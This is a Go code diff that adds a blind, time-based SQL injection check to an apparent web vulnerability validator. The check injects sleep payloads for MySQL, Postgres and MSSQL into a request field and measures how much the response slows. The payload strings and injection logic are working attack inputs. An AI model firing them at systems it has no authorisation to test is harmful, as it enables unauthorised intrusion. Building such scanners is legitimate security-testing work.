@@ -22,6 +22,15 @@ const (
 	sqliProbeCap     = 6
 	sqliProbeTimeout = 3 * time.Second
 	sqliTotalBudget  = 20 * time.Second
+	// sqliTimingFloor: a DB-sleep probe must add at least this much latency over
+	// the stable baseline to confirm (the sleep actually executed). Filters noise
+	// on a slow target. Blind-timing closes the documented "blind SQLi survives as
+	// refuted" gap: the reaction probes see no error-signature / status / body
+	// delta on a blind inject — only the latency jump gives it away.
+	sqliTimingFloor = 1 * time.Second
+	// sqliTimingTimeout: headroom for a real DB sleep (SLEEP(3)/pg_sleep(3)/
+	// WAITFOR '0:0:3') to finish and be measured — longer than sqliProbeTimeout.
+	sqliTimingTimeout = 6 * time.Second
 )
 
 type sqliProbe struct {
@@ -97,8 +106,38 @@ func ValidateSQLi(ctx context.Context, c Client, snap Snapshot) ProbeResult {
 			return res // one attributed reaction is enough; stop early
 		}
 	}
+
+	// Blind-timing phase: the reaction probes above only see error-signature /
+	// status / body-delta. A BLIND injection changes none of those — it just makes
+	// the DB sleep. Inject DB-sleep payloads (MySQL SLEEP, Postgres pg_sleep,
+	// MSSQL WAITFOR) into the first injectable field and confirm when the response
+	// latency jumps by >= sqliTimingFloor over the stable baseline.
+	timingProbes := buildSqliTimingProbes(snap)
+	for _, p := range timingProbes {
+		if time.Since(start) >= sqliTotalBudget {
+			res.Evidence = append(res.Evidence, "timing budget exhausted")
+			break
+		}
+		pctx, cancel := context.WithTimeout(ctx, sqliTimingTimeout)
+		req, err := requestFromSnapshot(pctx, p.snap)
+		var cap *Capture
+		if err == nil {
+			cap, err = c.Do(pctx, req)
+		}
+		cancel()
+		if err != nil {
+			res.Evidence = append(res.Evidence, fmt.Sprintf("timing probe %s: %v", p.label, err))
+			continue // one timing probe failing does not abort the phase
+		}
+		if delta := cap.Latency - baseline.Latency; delta >= sqliTimingFloor {
+			res.Outcome = Confirmed
+			res.Evidence = append(res.Evidence, fmt.Sprintf("blind timing: probe %s latency +%dms vs baseline %dms", p.label, delta.Milliseconds(), baseline.Latency.Milliseconds()))
+			return res
+		}
+	}
+
 	res.Outcome = Refuted
-	res.Evidence = append(res.Evidence, fmt.Sprintf("no reaction across %d probes", len(probes)))
+	res.Evidence = append(res.Evidence, fmt.Sprintf("no reaction across %d probes + %d timing probes", len(probes), len(timingProbes)))
 	return res
 }
 
@@ -175,6 +214,63 @@ func buildSqliProbes(snap Snapshot) []sqliProbe {
 	}
 	if len(out) > sqliProbeCap {
 		out = out[:sqliProbeCap]
+	}
+	return out
+}
+
+// sqliTimingPayloads are DB-dialect sleep probes for the blind-timing phase.
+// Each makes the request carry a marker (SLEEP / WAITFOR) that a blind
+// injection would actually execute; the validator measures the latency jump,
+// not the response shape.
+var sqliTimingPayloads = []struct {
+	label   string
+	payload string
+}{
+	{"mysql-sleep", `x' AND SLEEP(3)-- `},
+	{"pg-sleep", `x' AND pg_sleep(3)-- `},
+	{"mssql-waitfor", `x'; WAITFOR DELAY '0:0:3'-- `},
+}
+
+// buildSqliTimingProbes injects the DB-sleep payloads into the first injectable
+// field (query param first, else first form field) — the same field selection
+// the reaction probes use — and returns one probe per dialect. Nil when the
+// snapshot carries no injectable field.
+func buildSqliTimingProbes(snap Snapshot) []sqliProbe {
+	u, err := url.Parse(snap.URL)
+	if err != nil {
+		return nil
+	}
+	query := cloneValues(u.Query())
+	formNames, form, hasForm := formFields(snap, 1)
+
+	var field string
+	onForm := false
+	if ks := sortedKeys(query); len(ks) > 0 {
+		field = ks[0]
+	} else if hasForm && len(formNames) > 0 {
+		field = formNames[0]
+		onForm = true
+	} else {
+		return nil
+	}
+
+	var out []sqliProbe
+	for _, tp := range sqliTimingPayloads {
+		q := cloneValues(query)
+		nu := *u
+		ns := Snapshot{Method: snap.Method, Headers: snap.Headers}
+		if onForm {
+			f := cloneValues(form)
+			f.Set(field, f.Get(field)+tp.payload)
+			nu.RawQuery = q.Encode()
+			ns.Body = []byte(f.Encode())
+		} else {
+			q.Set(field, q.Get(field)+tp.payload)
+			nu.RawQuery = q.Encode()
+			ns.Body = snap.Body
+		}
+		ns.URL = nu.String()
+		out = append(out, sqliProbe{label: tp.label, snap: ns})
 	}
 	return out
 }
